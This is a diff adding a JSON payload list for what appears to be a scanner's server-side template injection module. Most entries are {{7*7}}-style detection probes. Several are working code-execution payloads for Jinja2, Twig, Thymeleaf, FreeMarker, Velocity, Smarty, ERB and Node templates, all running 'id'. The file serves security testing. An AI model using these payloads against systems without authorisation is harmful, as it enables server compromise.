@@ -1,0 +1,223 @@
+[
+ {
+  "id": "ssti-001",
+  "module": "ssti",
+  "kind": "arg",
+  "name": "id",
+  "value": "{{7*7}}"
+ },
+ {
+  "id": "ssti-002",
+  "module": "ssti",
+  "kind": "arg",
+  "name": "id",
+  "value": "{{ 7*7 }}"
+ },
+ {
+  "id": "ssti-003",
+  "module": "ssti",
+  "kind": "arg",
+  "name": "id",
+  "value": "${7*7}"
+ },
+ {
+  "id": "ssti-004",
+  "module": "ssti",
+  "kind": "arg",
+  "name": "id",
+  "value": "#{7*7}"
+ },
+ {
+  "id": "ssti-005",
+  "module": "ssti",
+  "kind": "arg",
+  "name": "id",
+  "value": "*{7*7}"
+ },
+ {
+  "id": "ssti-006",
+  "module": "ssti",
+  "kind": "arg",
+  "name": "id",
+  "encoded": true,
+  "value": "<%= 7*7 %>"
+ },
+ {
+  "id": "ssti-007",
+  "module": "ssti",
+  "kind": "arg",
+  "name": "id",
+  "value": "{{7*'7'}}"
+ },
+ {
+  "id": "ssti-008",
+  "module": "ssti",
+  "kind": "arg",
+  "name": "id",
+  "value": "@(7*7)"
+ },
+ {
+  "id": "ssti-009",
+  "module": "ssti",
+  "kind": "arg",
+  "name": "id",
+  "value": "${{7*7}}"
+ },
+ {
+  "id": "ssti-010",
+  "module": "ssti",
+  "kind": "arg",
+  "name": "id",
+  "encoded": true,
+  "value": "%7B%7B7*7%7D%7D"
+ },
+ {
+  "id": "ssti-011",
+  "module": "ssti",
+  "kind": "arg",
+  "name": "id",
+  "value": "{{''.__class__.__mro__[1].__subclasses__()}}"
+ },
+ {
+  "id": "ssti-012",
+  "module": "ssti",
+  "kind": "arg",
+  "name": "id",
+  "value": "{{request.application.__globals__}}"
+ },
+ {
+  "id": "ssti-013",
+  "module": "ssti",
+  "kind": "arg",
+  "name": "id",
+  "encoded": true,
+  "value": "{% import os %}{{ os.popen('id').read() }}"
+ },
+ {
+  "id": "ssti-014",
+  "module": "ssti",
+  "kind": "arg",
+  "name": "id",
+  "value": "{{_self.env.registerUndefinedFilterCallback('exec')}}"
+ },
+ {
+  "id": "ssti-015",
+  "module": "ssti",
+  "kind": "arg",
+  "name": "id",
+  "value": "{{cycler.__init__.__globals__.os.popen('id').read()}}"
+ },
+ {
+  "id": "ssti-016",
+  "module": "ssti",
+  "kind": "arg",
+  "name": "id",
+  "value": "{{ lipsum.__globals__['os'].popen('id').read() }}"
+ },
+ {
+  "id": "ssti-017",
+  "module": "ssti",
+  "kind": "arg",
+  "name": "id",
+  "value": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}"
+ },
+ {
+  "id": "ssti-018",
+  "module": "ssti",
+  "kind": "arg",
+  "name": "id",
+  "value": "${T(java.lang.Runtime).getRuntime().exec('id')}"
+ },
+ {
+  "id": "ssti-019",
+  "module": "ssti",
+  "kind": "arg",
+  "name": "id",
+  "value": "<#assign ex=\"freemarker.template.utility.Execute\"?new()>${ex(\"id\")}"
+ },
+ {
+  "id": "ssti-020",
+  "module": "ssti",
+  "kind": "arg",
+  "name": "id",
+  "value": "#set($x=$class.inspect(\"java.lang.Runtime\").type.getRuntime().exec(\"id\"))"
+ },
+ {
+  "id": "ssti-021",
+  "module": "ssti",
+  "kind": "arg",
+  "name": "id",
+  "value": "{php}system('id');{/php}"
+ },
+ {
+  "id": "ssti-022",
+  "module": "ssti",
+  "kind": "arg",
+  "name": "id",
+  "encoded": true,
+  "value": "<%= system('id') %>"
+ },
+ {
+  "id": "ssti-023",
+  "module": "ssti",
+  "kind": "arg",
+  "name": "id",
+  "encoded": true,
+  "value": "<%= `id` %>"
+ },
+ {
+  "id": "ssti-024",
+  "module": "ssti",
+  "kind": "arg",
+  "name": "id",
+  "value": "{{'a'.constructor.constructor('return process')().mainModule.require('child_process').execSync('id')}}"
+ },
+ {
+  "id": "ssti-025",
+  "module": "ssti",
+  "kind": "arg",
+  "name": "id",
+  "value": "__${T(java.lang.Runtime).getRuntime().exec('id')}__::.x"
+ },
+ {
+  "id": "ssti-026",
+  "module": "ssti",
+  "kind": "arg",
+  "name": "id",
+  "encoded": true,
+  "value": "{% for x in ().__class__.__base__.__subclasses__() %}{{x}}{% endfor %}"
+ },
+ {
+  "id": "ssti-027",
+  "module": "ssti",
+  "kind": "arg",
+  "name": "id",
+  "value": "{{ self._TemplateReference__context.cycler.__init__.__globals__.os }}"
+ },
+ {
+  "id": "ssti-028",
+  "module": "ssti",
+  "kind": "form",
+  "name": "name",
+  "value": "{{7*7}}"
+ },
+ {
+  "id": "ssti-029",
+  "module": "ssti",
+  "kind": "json",
+  "value": "{\"template\":\"{{7*7}}\"}"
+ },
+ {
+  "id": "ssti-030",
+  "module": "ssti",
+  "kind": "header",
+  "name": "user-agent",
+  "value": "${7*7}"
+ },
+ {
+  "id": "ssti-031",
+  "module": "ssti",
+  "kind": "body",
+  "value": "<h1>${7*7}</h1>"
+ }
+]
